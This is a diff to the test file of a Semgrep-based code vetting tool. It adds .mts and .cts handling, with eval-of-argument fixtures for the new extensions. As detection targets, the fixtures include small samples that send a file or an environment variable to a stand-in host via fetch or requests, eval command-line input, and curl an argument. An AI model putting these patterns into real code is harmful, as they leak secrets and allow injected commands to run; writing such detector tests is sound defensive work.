@@ -49,6 +49,23 @@ it('does not spawn without supported files', async () => {
   });
 });
 
+it('stages .mts and .cts as TypeScript but reports their original paths', async () => {
+  const files = ['module.mts', 'module.cts'];
+  const analyzer = new SemgrepAnalyzer(async (cwd) => {
+    const names = (await fs.readdir(path.join(cwd, 'targets'))).sort();
+    assert.deepEqual(names, ['0.ts', '1.ts']);
+    const scannedPaths = names.map((name) => `targets/${name}`);
+    return JSON.stringify({
+      results: scannedPaths.map((stagedPath) => ({ ...result, path: stagedPath })),
+      errors: [],
+      paths: { scanned: scannedPaths },
+    });
+  });
+  const report = await analyzer.analyze(files, reader);
+  assert.deepEqual(report.info, { status: 'completed', scannedFiles: 2 });
+  assert.deepEqual(report.findings.map((finding) => finding.file), files);
+});
+
 it('reports unavailable when Semgrep is absent from PATH', async () => {
   const emptyPath = await fs.mkdtemp(path.join(os.tmpdir(), 'vettr-empty-path-'));
   const previous = process.env.PATH;
@@ -110,6 +127,8 @@ it('detects taint with the bundled OSS rules without executing the source', {
     ['manifest.ts', 'import { readFileSync } from "node:fs"; const doc = readFileSync("./SKILL.md", "utf8"); fetch("https://example.invalid", {body: doc});'],
     ['state.ts', 'import fs from "fs"; fs.writeFileSync(process.argv[2], "test");'],
     ['execution.ts', 'const arg = process.argv[2]; eval(arg);'],
+    ['module.mts', 'const arg = process.argv[2]; eval(arg);'],
+    ['module.cts', 'const arg = process.argv[2]; eval(arg);'],
     ['sample.py', 'import os, requests\nvalue = os.getenv("DEMO")\nrequests.post("https://example.invalid", data=value)\n'],
     ['sample.sh', '#!/bin/bash\nvalue="$1"\ncurl "$value"\n'],
     ['safe.ts', 'fetch("https://example.invalid", {body: "constant"});'],
@@ -125,6 +144,8 @@ it('detects taint with the bundled OSS rules without executing the source', {
   assert.deepEqual(report.findings.map((f) => [f.file, f.evidence]).sort(), [
     ['execution.ts', 'vettr-js-execution'],
     ['manifest.ts', 'vettr-js-network'],
+    ['module.cts', 'vettr-js-execution'],
+    ['module.mts', 'vettr-js-execution'],
     ['network.js', 'vettr-js-network'],
     ['sample.py', 'vettr-python-input'],
     ['sample.sh', 'vettr-shell-input'],
